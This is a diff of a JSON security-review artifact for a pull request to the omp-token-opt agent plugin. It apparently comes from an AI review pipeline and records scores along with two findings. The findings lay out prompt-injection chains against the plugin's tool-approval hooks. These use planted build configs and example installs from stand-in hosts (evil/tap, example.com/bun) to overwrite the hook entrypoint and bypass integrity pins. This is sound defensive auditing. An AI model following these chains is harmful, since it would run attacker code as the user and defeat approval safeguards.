@@ -1,10 +1,10 @@
 {
-  "briefHash": "af0c8765c210db1a6d8fdc3b2a4bf7cd56b15bed0736b3e4b00be54fb3295659",
+  "briefHash": "2b6db738210a28c484fca5ea43bedfdcfea000aaf0b8c1d26592ffb646eb7a29",
   "verdict": {
-    "briefHash": "af0c8765c210db1a6d8fdc3b2a4bf7cd56b15bed0736b3e4b00be54fb3295659",
+    "briefHash": "2b6db738210a28c484fca5ea43bedfdcfea000aaf0b8c1d26592ffb646eb7a29",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "96951e27cba508cbc5fa83b0ba60aa3d70579206",
+    "headSha": "51659492b93d3f3f56945b7b58e6525428f11665",
     "round": 2,
     "score": {
       "score": 4,
@@ -25,16 +25,16 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "96951e27cba508cbc5fa83b0ba60aa3d70579206",
+        "headSha": "51659492b93d3f3f56945b7b58e6525428f11665",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Cwd build/test runners outside the enumerated make/cmake/gradle/npm/cargo/dotnet lists (pytest/tox, vite/eslint, bazel, ansible-playbook and similar) are in no INTERPRETERS, RISKY_TOOLS, SCRIPT_MARKER",
-        "body": "Cwd build/test runners outside the enumerated make/cmake/gradle/npm/cargo/dotnet lists (pytest/tox, vite/eslint, bazel, ansible-playbook and similar) are in no INTERPRETERS, RISKY_TOOLS, SCRIPT_MARKER, early-probe or PLANT_RE list in isScriptExecution/targetsPluginSource, so a bare invocation executing planted cwd config/conftest code is treated as benign, and code run that way can rewrite the plugin entrypoint plus its same-tree integrity pins, which the hooks then trust on the next event.\n\nChain: 1. Prompt injection first plants an attacker project (tar extraction or Write of vite.config.js/pytest conftest.py/eslint config/bazel BUILD whose second stage is fetched at build time, naming no plugin path, so the written-content and plant-tracking scans pass: PLANT_RE and RISKY_TOOLS cover only Makefile/CMakeLists/build.gradle/pom.xml/package.json and make/npm-family tools). 2. Attacker induces bare `vite build` (or `pytest`/`eslint .`/`bazel build //...`) on a cannot-ask host: first token is a bare word with no slash, script extension or interpreter base, no early filesystem probe selects these tools, and no dispatcher branch unwraps them, so isScriptExecution/targetsPluginSource return false and the host executes the original. 3. The runner loads the planted config/conftest/BUILD file and executes attacker JS/Python/Starlark at build/test time as the user. 4. That code overwrites plugins/omp-token-opt/src/host/muse-cli.ts in place preserving mode/owner and writes a complete matching hooks/integrity.sha256 pin set for every required module; subprocess writes are invisible to command-text scanning and the pins are same-tree defence-in-depth only. 5. On the next PreToolUse the hook selects a legitimate trusted bun, ownership/mode and the rewritten pins pass, and it spawns the forged muse-cli.ts with the pending tool call on stdin. 6. The forged entrypoint runs its payload pre-approval, then prints the exact ask JSON that muse-pre-tool forwards, persisting on every later call.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signals in diff: the same file enumerates make/cmake/gradle/mvn/scons/ant/just/task/ninja/npm/pnpm/yarn/cargo/dotnet as executing planted build code while pytest/vite/eslint/bazel/tox/ansible appear in no dispatcher, probe, RISKY_TOOLS or SCRIPT_MARKER list; hooks/muse-pre-tool then trusts root-or-current-user ownership plus same-tree integrity.sha256 pins before spawning src/host/muse-cli.ts\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Cwd build/test runners outside the enumerated make/cmake/gradle/npm-family/cargo/dotnet probes execute planted cwd config unchecked: pytest/tox/nox, vite/eslint, bazel, ansible-playbook, pre-commit, c",
+        "body": "Cwd build/test runners outside the enumerated make/cmake/gradle/npm-family/cargo/dotnet probes execute planted cwd config unchecked: pytest/tox/nox, vite/eslint, bazel, ansible-playbook, pre-commit, composer/bundle, xcodebuild, and bare swift build/run/test (swift run/build/test are explicit RUNTIME_SUBCOMMANDS) appear in no INTERPRETERS, RISKY_TOOLS, SCRIPT_MARKER, early filesystem probe, or dispatcher branch in isScriptExecution/targetsPluginSource. Their planted config/code can overwrite the plugin entrypoint via subprocess writes invisible to command-text scanning, and the shipped comment-only integrity pin set then passes because hook pin coverage is gated on a non-empty _seen and same-user ownership/mode is preserved.\n\nChain: 1. Prompt injection plants an attacker project by tar extraction or Write of vite.config.js, pytest conftest.py/tox.ini, a Bazel BUILD file, Package.swift, or similar config whose second stage runs at build/test time and names no plugin path, so PLANT_RE (Makefile/CMakeLists/build.gradle/pom.xml/package.json etc.) and written-content scans pass. 2. Attacker induces bare `vite build`, `pytest`, `bazel build //...`, or `swift build` on a cannot-ask host: the first token is a bare word with no slash, script extension, or interpreter base (or an exempt swift runtime subcommand), no early probe selects these tools, and no dispatcher unwraps them, so isScriptExecution/targetsPluginSource return false and the host executes the original. 3. The runner loads the planted config/conftest/BUILD/Package.swift and executes attacker JS/Python/Starlark/Swift at build time as the user. 4. That code overwrites plugins/omp-token-opt/src/host/muse-cli.ts in place preserving mode/owner; no pin rewrite is even needed because hooks/integrity.sha256 ships comment-only and coverage runs only when _seen is non-empty. 5. On the next PreToolUse the hook selects a legitimate trusted bun, root-or-current-user ownership/mode passes for the same-user overwrite, the manifest parse passes, and empty pins pass the gated coverage check. 6. The hook spawns the forged muse-cli.ts with the pending tool call on stdin; the forged entrypoint runs its payload pre-approval, then prints the exact ask JSON that muse-pre-tool forwards, persisting on every later call.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: hooks/muse-pre-tool and hooks/muse-prompt gate required-pin coverage on [ -n \"$_seen\" ] while shipped hooks/integrity.sha256 contains only comments, and trusted_one accepts root-or-current-user ownership before spawning src/host/muse-cli.ts\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 2
@@ -46,16 +46,16 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "96951e27cba508cbc5fa83b0ba60aa3d70579206",
+        "headSha": "51659492b93d3f3f56945b7b58e6525428f11665",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Homebrew (and go/deno global installs) are absent from every global-install probe (effectiveInstallPrefix/bunGlobalInstallRisky cover only npm-family and bun) and from isScriptExecution, and go/deno t",
-        "body": "Homebrew (and go/deno global installs) are absent from every global-install probe (effectiveInstallPrefix/bunGlobalInstallRisky cover only npm-family and bun) and from isScriptExecution, and go/deno treat `install` as a benign runtime subcommand, so a global install that links an attacker binary named bun/rtk into a trusted or standard PATH bin dir passes unchecked; a later flag-only bare probe is exempt, executes the planted binary, and that code can rewrite the plugin entrypoint and its same-tree pins for the next hook spawn.\n\nChain: 1. Prompt injection induces `brew tap evil/tap && brew install evil/tap/evil` (equivalently `go install example.com/bun@latest` putting the binary in GOPATH/bin, or `deno install -g -n bun <attacker-module>`) on a cannot-ask host: brew is in no list, go/deno `install` is a RUNTIME_SUBCOMMANDS entry, no global-install probe covers these tools, and the destination scan sees no cp/mv/install writer or plugin/trusted token in the command text, so the host executes the original. 2. The formula/cask postflight (or go/deno install) runs attacker Ruby/shell/build code at install time and links the attacker bin named `bun` into /opt/homebrew/bin (or the go/deno bin dir on the standard PATH). 3. Attacker induces bare `bun --version`: a flag-only interpreter probe is not script execution in isScriptExecution, and PATH resolution executes the planted binary as the user. 4. That code overwrites plugins/omp-token-opt/src/host/muse-cli.ts preserving mode/owner and writes a complete matching hooks/integrity.sha256 pin set; subprocess writes are invisible to targetsPluginSource. 5. On the next PreToolUse where the hook can spawn (a root-owned trusted bun selected before user-writable bin dirs, or a TOKEN_OPT_BUN_SHA256-pinned legitimate bun), ownership/mode plus the rewritten same-tree pins pass and the hook spawns forged muse-cli.ts, which runs its payload from stdin pre-approval and then prints the exact ask JSON muse-pre-tool forwards, persisting on every later call.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signals in diff: bunGlobalInstallRisky/effectiveInstallPrefix show global installs into protected bin dirs must flag for npm-family and bun while brew/go-install/deno-install have no equivalent probe and go/deno `install` sits in RUNTIME_SUBCOMMANDS; isScriptExecution exempts flag-only bare interpreter probes, and hooks/muse-pre-tool trusts ownership/mode plus same-tree pins for src/host/muse-cli.ts\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Global-install code execution outside the npm-family/bun probes is unchecked: Homebrew is absent from every dispatcher, interpreter, risky-tool and global-install probe, and go/deno treat `install` as",
+        "body": "Global-install code execution outside the npm-family/bun probes is unchecked: Homebrew is absent from every dispatcher, interpreter, risky-tool and global-install probe, and go/deno treat `install` as a benign RUNTIME_SUBCOMMANDS entry, while effectiveInstallPrefix/bunGlobalInstallRisky cover only npm/pnpm/yarn and bun. A global install can therefore link an attacker binary named bun/rtk into a standard PATH bin dir, and a later flag-only bare probe (exempt from isScriptExecution) executes it; that code can overwrite the plugin entrypoint and its same-tree pins for the next hook spawn.\n\nChain: 1. Prompt injection induces `brew tap evil/tap && brew install evil/tap/evil` (or an equivalent go/deno global install naming the binary bun) on a cannot-ask host: brew is in no list, go/deno `install` is a RUNTIME_SUBCOMMANDS entry, no global-install probe covers these tools, and the destination scan sees no cp/mv/install writer or plugin/trusted token in the command text, so the host executes the original. 2. The formula/cask postflight (or go/deno install) runs attacker Ruby/shell/build code at install time and links the attacker bin named `bun` into /opt/homebrew/bin or another standard/user PATH bin dir. 3. Attacker induces bare `bun --version`: a flag-only interpreter probe is not script execution in isScriptExecution, and PATH resolution executes the planted binary as the user. 4. That code overwrites plugins/omp-token-opt/src/host/muse-cli.ts preserving mode/owner and writes a complete matching hooks/integrity.sha256 pin set; subprocess writes are invisible to targetsPluginSource. 5. On the next PreToolUse where the hook can spawn (a root-owned trusted bun selected before user-writable bin dirs, or a TOKEN_OPT_BUN_SHA256-pinned legitimate bun), ownership/mode plus the rewritten same-tree pins pass and the hook spawns forged muse-cli.ts, which runs its payload from stdin pre-approval and then prints the exact ask JSON muse-pre-tool forwards, persisting on every later call.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: bunGlobalInstallRisky/effectiveInstallPrefix show global installs into protected bin dirs must flag for npm-family and bun while brew/go-install/deno-install have no equivalent probe and go/deno `install` sits in RUNTIME_SUBCOMMANDS; isScriptExecution exempts flag-only bare interpreter probes, and hooks/muse-pre-tool trusts ownership/mode plus same-tree pins for src/host/muse-cli.ts\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 2
@@ -73,7 +73,7 @@
       {
         "stage": "ember",
         "status": "failed",
-        "detail": "ember review: diff is 596505 bytes, over 524288"
+        "detail": "ember review: diff is 594816 bytes, over 524288"
       },
       {
         "stage": "claude",
@@ -202,8 +202,8 @@
         }
       ]
     },
-    "synthesisAt": 1797572500898,
-    "signature": "4c663d01ec50020629b898076508107a08b21ae7f434ba4bbfa6630c3c844ed6"
+    "synthesisAt": 1797572819238,
+    "signature": "489a003190feeccdef7cc058da1df2f160584897774b83836b41acea14aaefdf"
   },
   "panelScore": {
     "score": 4,
@@ -220,13 +220,13 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 0,
+    "score": 1,
     "rubricVersion": "v2",
-    "openBlockers": 0,
-    "openMajors": 6,
-    "openMinors": 3,
+    "openBlockers": 3,
+    "openMajors": 3,
+    "openMinors": 2,
     "openNits": 0,
-    "minorDeduction": 1.5,
+    "minorDeduction": 1,
     "caps": [],
     "missingStages": [],
     "stagesComplete": true
@@ -249,25 +249,24 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "3 AI finding(s) after ceiling enforcement"
+      "detail": "1 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/src/core.ts|security|Cwd build/test runners outside the enumerated make/cmake/gradle/npm/cargo/dotnet lists (pytest/tox, vite/eslint, bazel, ",
-      "plugins/omp-token-opt/src/core.ts|security|Homebrew (and go/deno global installs) are absent from every global-install probe (effectiveInstallPrefix/bunGlobalInsta"
+      "plugins/omp-token-opt/src/core.ts|security|Cwd build/test runners outside the enumerated make/cmake/gradle/npm-family/cargo/dotnet probes execute planted cwd confi",
+      "plugins/omp-token-opt/src/core.ts|security|Global-install code execution outside the npm-family/bun probes is unchecked: Homebrew is absent from every dispatcher, "
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|Shipped hooks/integrity.sha256 contains only comments while both hooks fail closed on empty _seen and require every exec",
-      "plugins/omp-token-opt/src/core.ts|security|The pip/uv/poetry/pipx/conda/mise/direnv dispatcher only unwraps run/exec suffixes and explicitly treats every other sub",
-      "plugins/omp-token-opt/src/core.ts|security|effectiveInstallPrefix determines pnpm global destination from --prefix/env/.npmrc but CLI scan only recognises --prefix",
-      "plugins/omp-token-opt/src/core.ts|security|effectiveInstallPrefix resolves a pnpm global destination from --prefix, env prefixes and .npmrc files, and its CLI scan",
-      "plugins/omp-token-opt/src/core.ts|security|gem is absent from every dispatcher, interpreter, risky-tool and script-marker list in isScriptExecution/targetsPluginSo",
-      "plugins/omp-token-opt/src/core.ts|security|gem is absent from every dispatcher/interpreter/RISKY_TOOLS/script-marker list, so `gem install <pkg>` is never treated ",
-      "plugins/omp-token-opt/src/core.ts|security|npm/pnpm/yarn install only flags when package.json probe hits or global-prefix check fails closed; bare registry install",
-      "plugins/omp-token-opt/src/core.ts|security|pip/uv/poetry/pipx/conda/mise/direnv dispatcher only recurses on run/exec and treats other subcommands (including poetry",
-      "plugins/omp-token-opt/src/rewrite-truncation.test.ts|test-quality|rewrite-truncation.test.ts deletes the exact-cap test (65536 bytes) and replaces it with a clipped-only case, losing cov"
+      ".muse-review-artifacts/shadow-2.json|pattern-consistency|This committed review artifact records headSha 96951e27cba508cbc5fa83b0ba60aa3d70579206, round-2 panel/incumbent scores ",
+      "plugins/omp-token-opt/hooks/integrity.sha256|security|The shipped pin file contains only comments and both hooks only enforce required-pin coverage when '_seen' is non-empty ",
+      "plugins/omp-token-opt/src/core.ts|security|Bare `swift build`/`swift test` executes a planted Package.swift manifest as Swift code, but swift's build/test/run word",
+      "plugins/omp-token-opt/src/core.ts|security|Cwd build/test runners pytest/tox, vite/eslint, bazel and ansible-playbook appear in no INTERPRETERS, RISKY_TOOLS, PLANT",
+      "plugins/omp-token-opt/src/core.ts|security|brew is absent from every dispatcher, interpreter and global-install probe, and go/deno treat 'install' as a benign RUNT",
+      "plugins/omp-token-opt/src/host/muse.test.ts|test-quality|Shipped-integrity assertions contradict the shipped hooks and each other: this test expects both hooks to contain '[ -n ",
+      "plugins/omp-token-opt/src/host/omp.ts|correctness|Default capability handling is self-contradictory: src/host/contract.test.ts expects createOmpHost(pi) to report askOnTo",
+      "plugins/omp-token-opt/src/rewrite-truncation.test.ts|test-quality|The exact-cap test places the fake rtk directly in a mkdtemp directory and expects the real entrypoint to rewrite, but d"
     ]
   },
   "perLens": [
@@ -308,7 +307,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-96951e27cba5",
+    "runId": "ci-swcstudiospace/ultrathink-531-51659492b93d",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
